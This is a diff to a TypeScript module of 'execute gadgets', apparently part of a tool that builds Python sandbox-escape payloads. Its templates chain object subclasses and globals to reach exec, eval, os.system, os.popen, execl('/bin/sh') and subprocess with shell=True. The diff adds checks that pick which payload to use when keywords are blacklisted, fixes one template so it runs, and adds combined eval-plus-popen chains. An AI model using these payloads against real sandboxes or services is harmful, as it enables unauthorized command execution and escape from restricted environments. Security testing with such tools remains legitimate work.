@@ -31,7 +31,7 @@ export const executeGadgets: Gadget[] = [
     description: 'compile(code, "", "exec") then exec() — multi-step bypass',
     produces: 'execute',
     requires: {},
-    template: "compile({userCode}, '', 'exec')",
+    template: "exec(compile({userCode}, '', 'exec'))",
     priority: 3,
     check: (limitations) => {
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
@@ -217,6 +217,10 @@ export const executeGadgets: Gadget[] = [
     requires: { base: 'class_obj' },
     template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['exec']({userCode})",
     priority: 5,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_subclass_eval',
@@ -225,6 +229,10 @@ export const executeGadgets: Gadget[] = [
     requires: { base: 'class_obj' },
     template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['eval']({userCode})",
     priority: 5,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_subclass_os_system',
@@ -233,6 +241,10 @@ export const executeGadgets: Gadget[] = [
     requires: { base: 'class_obj' },
     template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('os').system({userCode})",
     priority: 6,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_subclass_import_os_popen',
@@ -241,6 +253,10 @@ export const executeGadgets: Gadget[] = [
     requires: { base: 'class_obj' },
     template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('os').popen({userCode}).read()",
     priority: 6,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_subclass_os_execl',
@@ -249,6 +265,10 @@ export const executeGadgets: Gadget[] = [
     requires: { base: 'class_obj' },
     template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('os').execl('/bin/sh', 'sh', '-c', {userCode})",
     priority: 7,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
   {
     id: 'execute_subclass_import_subprocess_call',
@@ -257,6 +277,10 @@ export const executeGadgets: Gadget[] = [
     requires: { base: 'class_obj' },
     template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('subprocess').call({userCode}, shell=True)",
     priority: 7,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
 
   // === One-liner execution (inline import via builtins) ===
@@ -367,18 +391,6 @@ export const executeGadgets: Gadget[] = [
     },
   },
   {
-    id: 'execute_self_dict_subclass_exec',
-    description: '{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'exec\']({userCode}) — dict subclass chain to exec',
-    produces: 'execute',
-    requires: {},
-    template: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['exec']({userCode})",
-    priority: 9,
-    check: (limitations) => {
-      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
-      return true;
-    },
-  },
-  {
     id: 'execute_self_str_subclass_exec',
     description: '\'\'.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'exec\']({userCode}) — string subclass chain to exec',
     produces: 'execute',
@@ -481,5 +493,25 @@ export const executeGadgets: Gadget[] = [
     template: "{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__['popen']({userCode}).read()",
     priority: 7,
     minPython: '3.11',
+  },
+
+  // === Multi-dependency gadgets (require builtins + os_module) ===
+  // These exercise the cartesian product path in the resolver and enable
+  // combined privilege (builtins for secure eval, os for command execution)
+  {
+    id: 'execute_builtins_eval_os_popen',
+    description: '{builtins}[\'eval\']({os}.popen({userCode}).read()) — eval the output of an os command (needs builtins + os)',
+    produces: 'execute',
+    requires: { builtins: 'builtins', os: 'os_module' },
+    template: "{builtins}['eval']({os}.popen({userCode}).read())",
+    priority: 3,
+  },
+  {
+    id: 'execute_builtins_exec_os_popen',
+    description: '{builtins}[\'exec\']({os}.popen({userCode}).read()) — exec the output of an os command (needs builtins + os)',
+    produces: 'execute',
+    requires: { builtins: 'builtins', os: 'os_module' },
+    template: "{builtins}['exec']({os}.popen({userCode}).read())",
+    priority: 3,
   },
 ];
